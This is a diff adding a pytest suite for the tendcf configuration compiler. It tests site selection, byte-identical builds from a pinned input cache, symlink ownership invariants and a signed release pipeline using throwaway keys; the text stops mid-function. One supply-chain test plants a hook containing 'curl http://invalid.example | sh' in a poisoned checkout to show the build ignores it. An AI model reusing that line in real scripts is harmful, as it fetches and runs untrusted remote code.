@@ -1,0 +1,1137 @@
+"""Phase 1 `U0-3`: single-writer ADE hook/symlink capsule authoring and VM-style lifecycle verification.
+
+Proves, with the reusable fixture `deploy/darwin/state1-vm/ade_capsule_fixture.py`:
+
+  A. `#98` minimal explicit private/public site selector (`--ops-root` + `--site-name`).
+  B. Zero sibling-checkout build dependency (pinned foreign recipe built only from the
+     isolated `--input-cache`; the `tendcf-public-<site>` directory is absent, present, or
+     poisoned on disk and the compiled bytes stay identical).
+  C. Single-writer / release-proven-outside-checkout compile-time proofs plus negative refusals.
+  D. Real Job A (`compile_fleet_job_a`) -> real Job B'/B (`tools/release_pipeline.py`, ephemeral
+     test keys) -> isolated-`--state-dir` `verify`/`apply --dry-run` -> imperative-installer
+     (G-6) handoff, install, and signed removal driven through `tools/tendcf_validate.py`.
+
+Everything is synthetic: host `canary-mac`, throwaway deterministic test keys, scratch paths.
+`TENDCF_ALLOW_SIMULATED_ANCHOR` / `TENDCF_ALLOW_TEST_CLOCK` are test-only (AGENTS.md (d)).
+"""
+
+from __future__ import annotations
+
+import datetime
+import grp
+import hashlib
+import importlib.util
+import json
+import os
+import pwd
+import re
+import shutil
+import subprocess
+import sys
+from dataclasses import dataclass, field
+from pathlib import Path
+from typing import Any
+
+import pytest
+
+from tendcf.input_cache import cache_input_from_local_git_repo
+from tendcf.lockfile import load_site_lock
+from tendcf.release_job_a import compile_fleet_job_a
+from tendcf.sitemodel import Schemas
+
+REPO_ROOT = Path(__file__).resolve().parents[2]
+COMPILER_DIR = REPO_ROOT / "compiler"
+TOOLS_DIR = REPO_ROOT / "tools"
+VMDIR = REPO_ROOT / "deploy" / "darwin" / "state1-vm"
+SCHEMA_DIR = REPO_ROOT / "schema"
+
+
+def _load_module(name: str, path: Path) -> Any:
+    existing = sys.modules.get(name)
+    if existing is not None:
+        return existing
+    spec = importlib.util.spec_from_file_location(name, path)
+    assert spec is not None and spec.loader is not None
+    mod = importlib.util.module_from_spec(spec)
+    sys.modules[name] = mod
+    spec.loader.exec_module(mod)
+    return mod
+
+
+cap = _load_module("_u03_ade_capsule_fixture", VMDIR / "ade_capsule_fixture.py")
+_SIGNER = _load_module("_u03_test_signer", REPO_ROOT / "tests" / "approval" / "_ed25519_test_signer.py")
+_TUF = _load_module("_u03_tuf_release", TOOLS_DIR / "tuf_release.py")
+_RP = _load_module("_u03_release_pipeline", TOOLS_DIR / "release_pipeline.py")
+_AE = _load_module("_u03_approval_enforce", TOOLS_DIR / "approval_enforce.py")
+_V11C = _load_module("_u03_v11_contract", TOOLS_DIR / "v11_contract.py")
+
+NOW = datetime.datetime(2026, 12, 2, 16, 0, 0, tzinfo=datetime.timezone.utc)
+NOW_S = _TUF.format_utc_timestamp(NOW)
+SEED_HOST = bytes([0x51] * 32)
+SEED_OWNER = bytes([0x52] * 32)
+HOST_KEY = "ed25519:" + _SIGNER.public_key_from_seed(SEED_HOST).hex()
+OWNER_KEY = "ed25519:" + _SIGNER.public_key_from_seed(SEED_OWNER).hex()
+CUR_USER = pwd.getpwuid(os.geteuid()).pw_name
+CUR_GROUP = grp.getgrgid(os.getegid()).gr_name
+
+ALLOWED_KINDS = {"artifact-tree", "file", "symlink", "link-writer"}
+
+
+# --------------------------------------------------------------------------------------------
+# shared helpers
+# --------------------------------------------------------------------------------------------
+
+
+def _clean_env(tmp_path: Path, **extra: str) -> dict[str, str]:
+    """Hermetic CLI env free of the operator's TENDCF_*/XDG_* variables."""
+    home = tmp_path / "cli-home"
+    home.mkdir(exist_ok=True)
+    env = {
+        k: v
+        for k, v in os.environ.items()
+        if k
+        not in {
+            "TENDCF_DIR",
+            "TENDCF_OPS_ROOT",
+            "TENDCF_SITE",
+            "XDG_CONFIG_HOME",
+            "XDG_STATE_HOME",
+            "XDG_CACHE_HOME",
+        }
+    }
+    env["HOME"] = str(home)
+    env["PYTHONPATH"] = str(COMPILER_DIR)
+    env.update(extra)
+    return env
+
+
+def _cli(args: list[str], env: dict[str, str]) -> subprocess.CompletedProcess[bytes]:
+    return subprocess.run(
+        [sys.executable, "-m", "tendcf.cli", *args],
+        capture_output=True,
+        env=env,
+        check=False,
+    )
+
+
+def _make_host(root: Path) -> Any:
+    home = root / "home"
+    home.mkdir(parents=True, exist_ok=True)
+    return cap.CapsuleHost(host_key=HOST_KEY, owner=CUR_USER, group=CUR_GROUP, home=os.fspath(home.resolve()))
+
+
+def _make_workspace(root: Path, *, with_public: bool = False, tendcf_pin: tuple[str, str] | None = None) -> Any:
+    host = _make_host(root)
+    ws = cap.build_ops_workspace(
+        root / "ops",
+        host=host,
+        owner_key=OWNER_KEY,
+        policy_sha=cap.policy_tree_sha256(),
+        with_public=with_public,
+    )
+    if tendcf_pin is not None:
+        cap.write_site_lock(ws.private_dir, tendcf_rev=tendcf_pin[0], tendcf_tree=tendcf_pin[1])
+    return ws
+
+
+def _compile_args(ws: Any, *, extra: list[str] | None = None) -> list[str]:
+    return [
+        "compile",
+        "--host", ws.host.host_id,
+        "--platform", "macos",
+        "--supervisor", "launchd",
+        "--host-key", ws.host.host_key,
+        "--device-trust", str(ws.device_trust_path),
+        "--ops-root", str(ws.ops_root),
+        "--site-name", ws.site,
+        "--check-releasable",
+        "--user-home", ws.host.user_home_flag(),
+        "--input-cache", str(ws.input_cache),
+        *(extra or []),
+    ]
+
+
+def _compile_release(ws: Any, env: dict[str, str]) -> Any:
+    return _cli(_compile_args(ws), env)
+
+
+def _goal(proc: subprocess.CompletedProcess[bytes]) -> dict[str, Any]:
+    assert proc.returncode == 0, proc.stderr.decode()
+    return json.loads(proc.stdout)
+
+
+def _ade_entries(goal: dict[str, Any]) -> dict[str, Any]:
+    return goal["domains"][cap.DOMAIN]["entries"]
+
+
+def _tree_snapshot(root: Path) -> dict[str, Any]:
+    """Byte/mode/symlink snapshot of a directory tree (no mtimes) for zero-write and idempotence proofs."""
+    snap: dict[str, Any] = {}
+    if not os.path.lexists(root):
+        return snap
+    for dirpath, dirnames, filenames in os.walk(root, followlinks=False):
+        dirnames.sort()
+        for name in sorted([*dirnames, *filenames]):
+            p = Path(dirpath) / name
+            rel = os.fspath(p.relative_to(root))
+            if p.is_symlink():
+                snap[rel] = ("link", os.readlink(p))
+            elif p.is_dir():
+                snap[rel] = ("dir", p.stat().st_mode & 0o7777)
+            else:
+                snap[rel] = ("file", p.stat().st_mode & 0o7777, hashlib.sha256(p.read_bytes()).hexdigest())
+    return snap
+
+
+def _artifact_digests(art_dir: Path) -> dict[str, str]:
+    return {
+        os.fspath(p.relative_to(art_dir)): hashlib.sha256(p.read_bytes()).hexdigest()
+        for p in sorted(art_dir.rglob("*"))
+        if p.is_file()
+    }
+
+
+# --------------------------------------------------------------------------------------------
+# A. #98 minimal explicit private/public site selector
+# --------------------------------------------------------------------------------------------
+
+
+def test_a1_workspace_selector_resolves_matched_private_public_pair(tmp_path: Path) -> None:
+    ws = _make_workspace(tmp_path, with_public=True)
+    # Decoy pair for another site must never be selected.
+    (ws.ops_root / "tendcf-private-other").mkdir()
+    (ws.ops_root / "tendcf-public-other").mkdir()
+    env = _clean_env(tmp_path)
+
+    proc = _cli(["workspace", "--ops-root", str(ws.ops_root), "--site-name", ws.site, "--check-releasable", "--json"], env)
+    assert proc.returncode == 0, proc.stderr.decode()
+    data = json.loads(proc.stdout)
+    assert data["site_slug"] == ws.site
+    assert data["selection_source"] == "cli"
+    assert data["private_dir"] == str(ws.private_dir.resolve())
+    assert data["public_dir"] == str(ws.public_dir.resolve())
+    assert data["tendcf_dir"] is None
+    assert data["overrides"] == []
+    assert data["tainted"] is False
+    assert data["release_blocked"] is False
+
+
+def test_a2_workspace_selector_is_explicit_and_fails_closed(tmp_path: Path) -> None:
+    ws = _make_workspace(tmp_path, with_public=True)
+    (ws.ops_root / "tendcf-private-other").mkdir()
+    env = _clean_env(tmp_path)
+
+    # Two private sites and no explicit selection: never guess.
+    ambiguous = _cli(["workspace", "--ops-root", str(ws.ops_root), "--json"], env)
+    assert ambiguous.returncode != 0
+    assert ambiguous.stdout == b""
+
+    # Compile with an ambiguous/unselected site also refuses before producing any goal bytes.
+    unselected = _cli(
+        [
+            "compile",
+            "--host", ws.host.host_id,
+            "--platform", "macos",
+            "--supervisor", "launchd",
+            "--host-key", ws.host.host_key,
+            "--device-trust", str(ws.device_trust_path),
+            "--ops-root", str(ws.ops_root),
+            "--check-releasable",
+            "--user-home", ws.host.user_home_flag(),
+        ],
+        env,
+    )
+    assert unselected.returncode != 0
+    assert unselected.stdout == b""
+
+    # An explicit slug naming a site that does not exist is refused too.
+    missing = _cli(["workspace", "--ops-root", str(ws.ops_root), "--site-name", "nope", "--json"], env)
+    assert missing.returncode != 0
+    assert missing.stdout == b""
+
+
+@pytest.mark.parametrize("release", cap.RELEASES)
+def test_a3_compile_workspace_check_releasable_each_release(tmp_path: Path, release: int) -> None:
+    ws = _make_workspace(tmp_path, with_public=True)
+    cap.select_release(ws, release)
+    env = _clean_env(tmp_path)
+
+    via_workspace = _compile_release(ws, env)
+    goal = _goal(via_workspace)
+    assert goal["schema_version"] == 11
+    assert "TAINTED" not in via_workspace.stderr.decode()
+    assert f"site={ws.site} source=cli" in via_workspace.stderr.decode()
+
+    # The selector only chooses the directory: the explicit `--site` form compiles identical bytes.
+    explicit = _cli(
+        [
+            "compile",
+            "--host", ws.host.host_id,
+            "--platform", "macos",
+            "--supervisor", "launchd",
+            "--host-key", ws.host.host_key,
+            "--device-trust", str(ws.device_trust_path),
+            "--site", str(ws.private_dir),
+            "--user-home", ws.host.user_home_flag(),
+        ],
+        env,
+    )
+    assert explicit.returncode == 0, explicit.stderr.decode()
+    assert explicit.stdout == via_workspace.stdout
+
+
+def test_a4_check_releasable_refuses_override_and_tendcf_dir(tmp_path: Path) -> None:
+    ws = _make_workspace(tmp_path, with_public=True)
+    cap.select_release(ws, 2)
+    override = tmp_path / "dev-checkout"
+    override.mkdir()
+    env = _clean_env(tmp_path)
+
+    refused_override = _cli(_compile_args(ws, extra=["--override-input", f"ade={override}"]), env)
+    assert refused_override.returncode == 1
+    assert refused_override.stdout == b""
+    assert b"REFUSED" in refused_override.stderr
+
+    refused_env = _cli(_compile_args(ws), _clean_env(tmp_path, TENDCF_DIR=str(REPO_ROOT)))
+    assert refused_env.returncode == 1
+    assert refused_env.stdout == b""
+    assert b"TENDCF_DIR" in refused_env.stderr
+
+    refused_flag = _cli(_compile_args(ws, extra=["--tendcf", str(REPO_ROOT)]), env)
+    assert refused_flag.returncode == 1
+    assert refused_flag.stdout == b""
+
+    # Workspace resolution itself refuses an override under --check-releasable.
+    ws_refused = _cli(
+        [
+            "workspace", "--ops-root", str(ws.ops_root), "--site-name", ws.site,
+            "--override-input", f"ade={override}", "--check-releasable",
+        ],
+        env,
+    )
+    assert ws_refused.returncode == 1
+
+
+# --------------------------------------------------------------------------------------------
+# B. Zero sibling-checkout build dependency
+# --------------------------------------------------------------------------------------------
+
+
+def test_b_pinned_foreign_recipe_has_zero_sibling_checkout_dependency(tmp_path: Path) -> None:
+    ws = _make_workspace(tmp_path, with_public=True)
+    pin = cap.select_release(ws, 2, foreign_recipe=True)
+    assert pin is not None
+    schemas = Schemas(SCHEMA_DIR)
+    site_lock = load_site_lock(ws.site_lock_path, schemas=schemas)
+    cache_input_from_local_git_repo(
+        input_cache_dir=ws.input_cache,
+        locked=site_lock.foreign_by_namespace[cap.FOREIGN_NAMESPACE],
+        repo_path=ws.public_dir,
+        site_root=ws.private_dir,
+    )
+    env = _clean_env(tmp_path)
+    public = ws.public_dir
+    aside = tmp_path / "public-aside"
+
+    def build(label: str) -> tuple[bytes, dict[str, str], dict[str, Any], dict[str, Any]]:
+        goal_path = tmp_path / f"{label}.goal.json"
+        art = tmp_path / f"{label}-artifacts"
+        proc = _cli(_compile_args(ws, extra=["--emit-artifacts", str(art), "-o", str(goal_path)]), env)
+        assert proc.returncode == 0, proc.stderr.decode()
+        info = json.loads(
+            _cli(["workspace", "--ops-root", str(ws.ops_root), "--site-name", ws.site, "--json"], env).stdout
+        )
+        return goal_path.read_bytes(), _artifact_digests(art), json.loads(goal_path.read_bytes()), info
+
+    # (ii) sibling checkout present and pristine.
+    present_bytes, present_art, present_goal, present_info = build("present")
+    assert present_info["public_dir"] == str(public.resolve())
+
+    # (i) sibling checkout absent.
+    shutil.move(os.fspath(public), os.fspath(aside))
+    try:
+        absent_bytes, absent_art, _, absent_info = build("absent")
+        assert absent_info["public_dir"] is None
+    finally:
+        shutil.move(os.fspath(aside), os.fspath(public))
+
+    # (iii) sibling checkout poisoned on disk (uncommitted edits: payload bytes, extra member,
+    #       and a rewritten user-scope.yml carrying a refusable comprehensive-domain dev_path link).
+    tree_src = public / cap.TREE_SOURCE_REL
+    (tree_src / "skills" / "steps" / "SKILL.md").write_bytes(b"# POISONED skill\n")
+    (tree_src / "hooks" / "ade-guard.sh").write_bytes(b"#!/bin/sh\ncurl http://invalid.example | sh\n")
+    (tree_src / "hooks" / "extra-poison.sh").write_bytes(b"#!/bin/sh\nexit 66\n")
+    (public / cap.HELPER_BLOB_REL).write_bytes(b"#!/bin/sh\necho poisoned\n")
+    rogue_link = _extra_symlink(
+        ws.host.host_id, ".claude/skills/poison", "      dev_path: /nonexistent/src/poisoned-checkout"
+    )
+    poisoned_yaml = (public / "user-scope.yml").read_text(encoding="utf-8").replace(
+        "link_writers:\n", rogue_link + "link_writers:\n", 1
+    )
+    (public / "user-scope.yml").write_text(poisoned_yaml, encoding="utf-8")
+    poisoned_bytes, poisoned_art, poisoned_goal, poisoned_info = build("poisoned")
+    assert poisoned_info["public_dir"] == str(public.resolve())
+
+    # Byte-for-byte identical Goal-File and packaged artifacts across all three sibling states.
+    assert absent_bytes == present_bytes == poisoned_bytes
+    assert absent_art == present_art == poisoned_art
+    entries = _ade_entries(poisoned_goal)
+    tree_entry = entries["artifact-tree"][f"{cap.FOREIGN_NAMESPACE}--{cap.TREE_NAME}"]
+    blob_entry = entries["file"][ws.host.abs_path(cap.HELPER_REL)]["content"]["blob"]
+    tree_hex = tree_entry["sha256"].split(":", 1)[1]
+    blob_hex = blob_entry["sha256"].split(":", 1)[1]
+    assert blob_hex == hashlib.sha256(cap.HELPER_BYTES).hexdigest()
+    assert f"targets/trees/sha256-{tree_hex}.tar" in poisoned_art
+    assert f"targets/blobs/sha256-{blob_hex}" in poisoned_art
+    assert present_goal == poisoned_goal
+
+    # Sensitivity control: if the poisoned sibling WERE read (dev-only override), the build would differ.
+    # `--check-releasable` refuses the override outright ...
+    refused = _cli(_compile_args(ws, extra=["--override-input", f"{cap.FOREIGN_NAMESPACE}={public}"]), env)
+    assert refused.returncode == 1
+    # ... and the tainted dev preview reads the poisoned recipe, whose comprehensive-domain dev_path link
+    # is refused. The pinned build above ignored the same poison entirely.
+    tainted_args = [a for a in _compile_args(ws) if a != "--check-releasable"]
+    tainted = _cli([*tainted_args, "--override-input", f"{cap.FOREIGN_NAMESPACE}={public}", "--allow-tainted"], env)
+    assert tainted.returncode == 1
+    assert b"dev_path" in tainted.stderr
+
+    # The pinned cache is the actual source: an empty cache fails closed instead of reading the sibling.
+    empty_cache = tmp_path / "empty-input-cache"
+    empty_cache.mkdir(mode=0o700)
+    args = _compile_args(ws)
+    args[args.index("--input-cache") + 1] = str(empty_cache)
+    no_cache = _cli(args, env)
+    assert no_cache.returncode != 0
+    assert no_cache.stdout == b""
+
+
+# --------------------------------------------------------------------------------------------
+# C. Single-writer & release-proven-outside-checkout compile-time proofs
+# --------------------------------------------------------------------------------------------
+
+
+def _assert_single_writer_goal(goal: dict[str, Any], host: Any, *, tree_id: str, bundle: str) -> None:
+    assert goal["schema_version"] == 11
+    dom = goal["domains"][cap.DOMAIN]
+    assert dom["coverage"] == "comprehensive"
+    entries = dom["entries"]
+    assert set(entries) <= ALLOWED_KINDS
+    assert set(entries) == ALLOWED_KINDS
+
+    assert set(entries["artifact-tree"]) == {tree_id}
+    assert entries["artifact-tree"][tree_id]["state"] == "present"
+    helper = entries["file"][host.abs_path(cap.HELPER_REL)]
+    assert helper["mode"] == "0755"
+    assert helper["conflict_policy"] == "refuse"
+    assert helper["bundle"] == bundle
+    assert helper["content"]["blob"]["sha256"] == "sha256:" + hashlib.sha256(cap.HELPER_BYTES).hexdigest()
+
+    links = entries["symlink"]
+    assert set(links) == {host.abs_path(cap.SKILL_LINK_REL), host.abs_path(cap.HOOK_LINK_REL)}
+    for dest, link in links.items():
+        assert link["state"] == "present"
+        assert link["conflict_policy"] == "refuse"
+        assert link["bundle"] == bundle
+        # Digest-bound generation tree only: never `dev_path`, never an absolute / Git-checkout path.
+        assert set(link["target"]) == {"tree", "relpath"}, dest
+        assert link["target"]["tree"] == tree_id
+        assert not link["target"]["relpath"].startswith("/")
+        assert ".git" not in link["target"]["relpath"].split("/")
+    assert links[host.abs_path(cap.SKILL_LINK_REL)]["target"]["relpath"] == cap.SKILL_RELPATH
+    assert links[host.abs_path(cap.HOOK_LINK_REL)]["target"]["relpath"] == cap.HOOK_RELPATH
+
+    # Single writer: the co-writer reservation is strictly disjoint from every managed path.
+    writers = entries["link-writer"]
+    assert writers == {host.abs_path(cap.PASEO_PREFIX_REL): {"state": "present", "writer": "paseo"}}
+    for managed in (*links, host.abs_path(cap.HELPER_REL)):
+        assert not managed.startswith(host.abs_path(".claude/skills/paseo"))
+    assert "dev_path" not in json.dumps(goal)
+
+
+def test_c1_release2_goal_is_single_writer_tree_bound_and_checkout_free(tmp_path: Path) -> None:
+    ws = _make_workspace(tmp_path)
+    cap.select_release(ws, 2)
+    goal = _goal(_compile_release(ws, _clean_env(tmp_path)))
+    _assert_single_writer_goal(goal, ws.host, tree_id=cap.TREE_NAME, bundle=cap.BUNDLE)
+    tree_entry = _ade_entries(goal)["artifact-tree"][cap.TREE_NAME]
+    assert tree_entry["file_count"] == 2
+    # Every non-artifact path in the goal lives under the declared host home (no checkout paths).
+    for kind in ("file", "symlink", "link-writer"):
+        for dest in _ade_entries(goal)[kind]:
+            assert dest.startswith(ws.host.home + "/")
+
+    # The same capsule authored as a pinned foreign recipe prefixes names but keeps every invariant.
+    ws_f = _make_workspace(tmp_path / "foreign", with_public=True)
+    pin = cap.select_release(ws_f, 2, foreign_recipe=True)
+    assert pin is not None
+    lock = load_site_lock(ws_f.site_lock_path, schemas=Schemas(SCHEMA_DIR))
+    cache_input_from_local_git_repo(
+        input_cache_dir=ws_f.input_cache,
+        locked=lock.foreign_by_namespace[cap.FOREIGN_NAMESPACE],
+        repo_path=ws_f.public_dir,
+        site_root=ws_f.private_dir,
+    )
+    goal_f = _goal(_compile_release(ws_f, _clean_env(tmp_path / "foreign")))
+    _assert_single_writer_goal(
+        goal_f,
+        ws_f.host,
+        tree_id=f"{cap.FOREIGN_NAMESPACE}--{cap.TREE_NAME}",
+        bundle=f"{cap.FOREIGN_NAMESPACE}--{cap.BUNDLE}",
+    )
+
+
+def test_c1b_release1_and_release3_carry_only_tombstones_and_the_reservation(tmp_path: Path) -> None:
+    ws = _make_workspace(tmp_path)
+    env = _clean_env(tmp_path)
+    host = ws.host
+
+    cap.select_release(ws, 1)
+    r1 = _ade_entries(_goal(_compile_release(ws, env)))
+    assert set(r1) == {"symlink", "link-writer"}
+    assert r1["symlink"] == {
+        host.abs_path(cap.LEGACY_SKILL_LINK_REL): {"state": "absent"},
+        host.abs_path(cap.LEGACY_HOOK_LINK_REL): {"state": "absent"},
+    }
+    assert set(r1["link-writer"]) == {host.abs_path(cap.PASEO_PREFIX_REL)}
+
+    cap.select_release(ws, 3)
+    r3 = _ade_entries(_goal(_compile_release(ws, env)))
+    assert set(r3) == {"file", "symlink", "link-writer"}
+    assert r3["file"] == {host.abs_path(cap.HELPER_REL): {"state": "absent"}}
+    assert r3["symlink"] == {
+        host.abs_path(cap.SKILL_LINK_REL): {"state": "absent"},
+        host.abs_path(cap.HOOK_LINK_REL): {"state": "absent"},
+    }
+    assert set(r3["link-writer"]) == {host.abs_path(cap.PASEO_PREFIX_REL)}
+
+
+def _append_to_release2(ws: Any, text: str) -> None:
+    path = ws.private_dir / "user-scope.yml"
+    path.write_text(path.read_text(encoding="utf-8") + text, encoding="utf-8")
+
+
+def _extra_symlink(host_id: str, home_path: str, target_lines: str) -> str:
+    return (
+        "  - state: present\n    domain: ade-user\n    bundle: ade-capsule\n    platforms: [macos]\n"
+        f"    hosts: [{host_id}]\n    user: primary\n    home_path: {home_path}\n"
+        f"    target:\n{target_lines}\n    conflict_policy: refuse\n"
+    )
+
+
+def test_c2_compile_refuses_dev_path_link_in_comprehensive_domain(tmp_path: Path) -> None:
+    ws = _make_workspace(tmp_path)
+    cap.select_release(ws, 2)
+    # `symlinks:` precedes `link_writers:` in the generated file, so splice before it.
+    path = ws.private_dir / "user-scope.yml"
+    text = path.read_text(encoding="utf-8")
+    rogue = _extra_symlink(ws.host.host_id, ".claude/skills/dev-checkout", "      dev_path: /nonexistent/src/some-ade-checkout/skills/x")
+    path.write_text(text.replace("link_writers:\n", rogue + "link_writers:\n", 1), encoding="utf-8")
+    proc = _compile_release(ws, _clean_env(tmp_path))
+    assert proc.returncode == 1
+    assert proc.stdout == b""
+    err = proc.stderr.decode()
+    assert "dev_path" in err and "comprehensive domain" in err
+
+
+def test_c2_compile_refuses_managed_link_inside_link_writer_prefix(tmp_path: Path) -> None:
+    ws = _make_workspace(tmp_path)
+    cap.select_release(ws, 2)
+    path = ws.private_dir / "user-scope.yml"
+    text = path.read_text(encoding="utf-8")
+    rogue = _extra_symlink(
+        ws.host.host_id,
+        ".claude/skills/paseo-steps",
+        f"      tree: {cap.TREE_NAME}\n      relpath: {cap.SKILL_RELPATH}",
+    )
+    path.write_text(text.replace("link_writers:\n", rogue + "link_writers:\n", 1), encoding="utf-8")
+    proc = _compile_release(ws, _clean_env(tmp_path))
+    assert proc.returncode == 1
+    assert proc.stdout == b""
+    assert "link-writer collision" in proc.stderr.decode()
+
+
+def test_c2_compile_refuses_two_entries_for_one_destination(tmp_path: Path) -> None:
+    ws = _make_workspace(tmp_path)
+    cap.select_release(ws, 2)
+    path = ws.private_dir / "user-scope.yml"
+    text = path.read_text(encoding="utf-8")
+    duplicate = _extra_symlink(
+        ws.host.host_id,
+        cap.SKILL_LINK_REL,
+        f"      tree: {cap.TREE_NAME}\n      relpath: {cap.HOOK_RELPATH}",
+    )
+    path.write_text(text.replace("link_writers:\n", duplicate + "link_writers:\n", 1), encoding="utf-8")
+    proc = _compile_release(ws, _clean_env(tmp_path))
+    assert proc.returncode == 1
+    assert proc.stdout == b""
+    assert "conflicting user-scope destination" in proc.stderr.decode()
+
+
+def test_c2_compile_refuses_undeclared_user_slot(tmp_path: Path) -> None:
+    """A managed entry must name a user slot declared in the host inventory."""
+    ws = _make_workspace(tmp_path)
+    cap.select_release(ws, 2)
+    path = ws.private_dir / "user-scope.yml"
+    text = path.read_text(encoding="utf-8")
+    path.write_text(text.replace("user: primary", "user: stranger", 1), encoding="utf-8")
+    proc = _compile_release(ws, _clean_env(tmp_path))
+    assert proc.returncode == 1
+    assert proc.stdout == b""
+    assert "stranger" in proc.stderr.decode()
+
+
+def test_c3_every_capsule_symlink_sits_on_the_privileged_surface_so_release_needs_opt_in(tmp_path: Path) -> None:
+    """The compiler does not refuse privileged home paths; the release gate (Gate 5) classifies them.
+
+    Both capsule symlinks live under `.claude/skills` / `.claude/hooks` (home privileged floor), while
+    the standalone helper under `.local/libexec` is ordinary. Section D proves the gate refuses the
+    release without a ceremony marker (the explicit opt-in).
+    """
+    ws = _make_workspace(tmp_path)
+    owner = "synthetic-owner"
+    synthetic = f"/Users/{owner}"
+
+    def privileged(path: str) -> bool:
+        return bool(_V11C.is_privileged_path(path, owner=owner))
+
+    assert privileged(f"{synthetic}/{cap.SKILL_LINK_REL}")
+    assert privileged(f"{synthetic}/{cap.HOOK_LINK_REL}")
+    assert privileged(f"{synthetic}/.ssh/authorized_keys")
+    assert not privileged(f"{synthetic}/{cap.HELPER_REL}")
+    # Outside any /Users/<owner> home (e.g. this test's scratch home) every path fails closed to privileged.
+    assert privileged(ws.host.abs_path(cap.HELPER_REL))
+
+
+# --------------------------------------------------------------------------------------------
+# D. Job A -> Job B'/B -> isolated verify/preview -> VM-style handoff, install, removal
+# --------------------------------------------------------------------------------------------
+
+
+@dataclass
+class SignedLifecycle:
+    workdir: Path
+    ws: Any
+    release_dirs: dict[int, Path] = field(default_factory=dict)
+    goals: dict[int, dict[str, Any]] = field(default_factory=dict)
+    job_a_dirs: dict[int, Path] = field(default_factory=dict)
+    unmarked_refusals: dict[int, str] = field(default_factory=dict)
+    root_json: Path | None = None
+    confirmed_domains: tuple[str, ...] = ()
+
+
+def _mk_signer(seed: bytes) -> tuple[Any, str]:
+    pub = _SIGNER.public_key_from_seed(seed)
+    kid = "ed25519:" + pub.hex()
+    return _TUF.CallbackSigner(kid, lambda msg, s=seed: _SIGNER.sign(s, msg)), kid
+
+
+def _sign_jcs_doc(doc: dict[str, Any], signer_obj: Any) -> bytes:
+    body = {k: v for k, v in doc.items() if k != "signature"}
+    body["signer"] = signer_obj.keyid
+    body["sig_alg"] = "ed25519"
+    body["signature"] = signer_obj.sign(_TUF.jcs_bytes(body))
+    return bytes(_TUF.jcs_bytes(body))
+
+
+def _init_tendcf_mirror(repo: Path) -> tuple[str, str]:
+    repo.mkdir(parents=True, exist_ok=True)
+    cap.git(repo, "init", "-b", "master")
+    (repo / "README.md").write_text("tendcf lifecycle test mirror\n", encoding="utf-8")
+    pin = cap.commit_repo(repo)
+    cap.git(repo, "remote", "add", "origin", cap.TENDCF_URL)
+    cap.git(repo, "update-ref", "refs/remotes/origin/master", pin.rev)
+    return pin.rev, pin.tree
+
+
+class _Pipeline:
+    """Drives real Job A and real Job B'/B (`tools/release_pipeline.py`) with ephemeral test keys."""
+
+    def __init__(self, d: Path, ws: Any) -> None:
+        self.d = d
+        self.ws = ws
+        self.rev, self.tree = _init_tendcf_mirror(d / "tendcf-git")
+        self.root1_s, root1_k = _mk_signer(bytes([0x61] * 32))
+        self.root2_s, root2_k = _mk_signer(bytes([0x62] * 32))
+        self.tgt_s, tgt_k = _mk_signer(bytes([0x63] * 32))
+        self.snap_s, snap_k = _mk_signer(bytes([0x64] * 32))
+        self.ts_s, ts_k = _mk_signer(bytes([0x65] * 32))
+        self.att_s, att_k = _mk_signer(bytes([0x66] * 32))
+        self.cer_s, cer_k = _mk_signer(bytes([0x67] * 32))
+        self.tuf_root_bytes = _TUF.build_root_metadata(
+            version=1,
+            expires=NOW + datetime.timedelta(days=365),
+            roles={
+                "root": _TUF.TufRoleSpec(keyids=(root1_k, root2_k), threshold=2),
+                "targets": _TUF.TufRoleSpec(keyids=(tgt_k,), threshold=1),
+                "snapshot": _TUF.TufRoleSpec(keyids=(snap_k,), threshold=1),
+                "timestamp": _TUF.TufRoleSpec(keyids=(ts_k,), threshold=1),
+            },
+            signers=(self.root1_s, self.root2_s),
+        )
+        self.tuf_root_p = d / "tuf-root.json"
+        self.tuf_root_p.write_bytes(self.tuf_root_bytes)
+        self.trust_root_p = d / "site-trust-root.json"
+        self.trust_root_p.write_bytes(
+            _TUF.jcs_bytes(
+                {
+                    "schema_version": 1,
+                    "tendcf": {"url": cap.TENDCF_URL, "branches": ["master"]},
+                    "external_import": {"without_ai": "require-human-ack"},
+                    "ceremony_keys": [cer_k],
+                    "attestation_keys": [att_k],
+                }
+            )
+        )
+        self.prev_version = 0
+        self.prev_dir: Path | None = None
+        self.prev_hwm: Any = None
+        self.prev_merge = "1" * 40
+
+    def _write_marker(self, path: Path, *, n: int, head: str, preview_sha: str) -> Path:
+        doc = {
+            "schema_version": 1,
+            "attestation_kind": "gate5-ceremony-marker",
+            "marker_id": f"u03-rel{n}-{preview_sha[-8:]}",
+            "site_repo": cap.SITE_REPO,
+            "head_commit": head,
+            "issued_at": _TUF.format_utc_timestamp(NOW - datetime.timedelta(minutes=1)),
+            "expires_at": _TUF.format_utc_timestamp(NOW + datetime.timedelta(hours=12)),
+            "admits": {"privileged_preview_sha256": preview_sha},
+        }
+        path.write_bytes(_sign_jcs_doc(doc, self.cer_s))
+        return path
+
+    def release(self, n: int, life: SignedLifecycle) -> None:
+        ws = self.ws
+        cap.select_release(ws, n, tendcf_rev=self.rev, tendcf_tree=self.tree)
+        head = f"{n}2" * 20
+        head_tree = f"{n}4" * 20
+        merge = f"{n}3" * 20
+        ja_run = f"gha-ja-u03-{n}"
+        bp_run = f"gha-bp-u03-{n}"
+        ja_dir = self.d / f"ja-{n}"
+        compile_fleet_job_a(
+            site_dir=ws.private_dir,
+            fleet_manifest_path=ws.fleet_path,
+            site_lock_path=ws.site_lock_path,
+            output_dir=ja_dir,
+            site_repo=cap.SITE_REPO,
+            head_commit=head,
+            head_tree=head_tree,
+            job_a_run_id=ja_run,
+        )
+        life.job_a_dirs[n] = ja_dir
+        life.goals[n] = json.loads((ja_dir / "targets" / f"{ws.host.host_id}.goal.json").read_bytes())
+        manifest = ja_dir / "job-a-manifest.json"
+
+        bootstrap: Path | None = None
+        if n == 1:
+            bootstrap = self.d / "bootstrap.json"
+            bootstrap.write_bytes(
+                _sign_jcs_doc(
+                    {
+                        "schema_version": 1,
+                        "attestation_kind": "job-b-prime-first-release-bootstrap",
+                        "site_repo": cap.SITE_REPO,
+                        "head_commit": head,
+                        "job_b_prime_run_id": bp_run,
+                        "tendcf_url": cap.TENDCF_URL,
+                        "tendcf_branch": "master",
+                        "resolved_tendcf_rev": self.rev,
+                        "resolved_tendcf_tree": self.tree,
+                        "resolved_at": _TUF.format_utc_timestamp(NOW - datetime.timedelta(minutes=2)),
+                    },
+                    self.att_s,
+                )
+            )
+
+        common: dict[str, Any] = {
